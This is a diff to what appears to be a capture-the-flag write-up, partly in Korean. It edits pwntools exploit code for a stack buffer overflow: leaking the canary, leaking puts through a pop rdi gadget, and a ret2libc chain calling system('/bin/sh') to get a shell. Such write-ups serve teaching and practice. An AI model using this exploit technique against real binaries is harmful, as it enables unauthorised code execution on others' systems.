@@ -37,7 +37,7 @@ puts_plt = p64(e.plt['puts'])
 puts_got = p64(e.got['puts'])
 puts_off = libc.sym['puts']
 system_off = libc.sym['system']
-binsh_off = next(libc.search('/bin/sh'))
+binsh_off = next(libc.search(b'/bin/sh'))
 pop_rdi_ret = p64(0x400853)
 ret = p64(0x400596)
 
@@ -61,7 +61,7 @@ payload2 = (b'A'*0x38)+canary+(b'A'*0x8)+pop_rdi_ret+binsh_addr+ret+system_addr
 p.sendlineafter(b'Buf: ', payload2)
 p.interactive()
 ```
-따라서 buf와 카나리 사이의 값은 0x38로 버퍼를 채워 출력 값의 노출된 카나리를 릭하여 두 번째 입력에서는 bof, 카나리를 이용하여 puu
+따라서 buf와 카나리 사이의 값은 0x38로 버퍼를 채워 출력 값의 노출된 카나리를 릭하여 두 번째 입력에서는 bof, 카나리를 이용하여 puts() 함수 got에 저장된 주소 값을 출력하기 위해 가젯 pop rdi ; ret을 이용하여 puts@plt(puts@got)를 만들고, return 값을 
 ![](c1f9a380a4.png)
 플래그를 얻을 수 있다.
 # Notes
